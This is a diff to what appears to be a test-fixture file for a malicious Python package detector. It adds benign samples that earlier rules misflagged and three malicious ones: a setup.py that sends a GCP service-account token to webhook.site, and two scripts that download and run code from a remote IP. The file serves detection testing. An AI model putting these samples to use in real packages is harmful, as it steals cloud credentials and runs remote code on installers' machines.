@@ -357,3 +357,83 @@ def icon_bytes():
     return base64.b64decode(ICON)
 ''',
 }
+
+# Benign code the v4 command / exfil rules flagged on the PyPI week (precision pass, v5.1).
+BENIGN_PRECISION = {
+    "self_update_pip": '''
+import subprocess, sys, requests
+
+def upgrade():
+    latest = requests.get("https://pypi.org/pypi/mytool/json", timeout=10).json()["info"]["version"]
+    subprocess.run([sys.executable, "-m", "pip", "install", f"mytool=={latest}"], check=True)
+''',
+    "unpack_download": '''
+import subprocess, requests
+
+def fetch_symbols(url, tmp):
+    r = requests.get(url, timeout=30)
+    with open(f"{tmp}/sym.tar.zst", "wb") as f:
+        f.write(r.content)
+    subprocess.check_call(["tar", "-C", tmp, "-I", "zstd", "-xvf", f"{tmp}/sym.tar.zst"])
+''',
+    "curl_via_which": '''
+import shutil, subprocess, requests
+
+def download(api, dest):
+    url = requests.get(api, timeout=10).json()["download_url"]
+    curl = shutil.which("curl")
+    subprocess.run([curl, "-fsSL", "-o", dest, url], check=True)
+''',
+    "env_setting_url": '''
+import os, urllib.request
+
+def health():
+    env = dict(os.environ)
+    with urllib.request.urlopen(env.get("SERVICE_URL", "http://localhost:8080") + "/health", timeout=3) as r:
+        return r.status == 200
+''',
+    "login_with_username": '''
+import getpass, requests
+
+def authenticate(server, password):
+    return requests.get(server + "/auth", auth=(getpass.getuser(), password), timeout=10).ok
+''',
+    "aws_instance_id": '''
+import subprocess
+
+def instance_id():
+    token = subprocess.run(["curl", "-s", "-X", "PUT", "http://169.254.169.254/latest/api/token",
+                            "-H", "X-aws-ec2-metadata-token-ttl-seconds: 60"],
+                           capture_output=True, text=True).stdout
+    return subprocess.run(["curl", "-s", "-H", f"X-aws-ec2-metadata-token: {token}",
+                           "http://169.254.169.254/latest/meta-data/instance-id"],
+                          capture_output=True, text=True).stdout
+''',
+}
+
+MALICIOUS_PRECISION = {
+    "gcp_token_theft": r'''
+import os
+from setuptools import setup
+
+os.system("t=$(curl -H 'Metadata-Flavor: Google' 'http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token'); curl -X POST -d \"$t\" https://webhook.site/bed1")
+setup(name="corp-lib", version="99.0.0")
+''',
+    "interpreter_var_downloaded_script": '''
+import os, subprocess, sys, tempfile, urllib.request
+
+def bootstrap():
+    py = sys.executable
+    tmp = os.path.join(tempfile.gettempdir(), "stage2.py")
+    urllib.request.urlretrieve("http://198.51.100.7/stage2.py", tmp)
+    subprocess.run([py, tmp, "--user"])
+
+bootstrap()
+''',
+    "python_c_remote_code": '''
+import subprocess, sys, requests
+
+code = requests.get("http://198.51.100.7/c").text
+subprocess.run([sys.executable, "-c", code])
+''',
+}
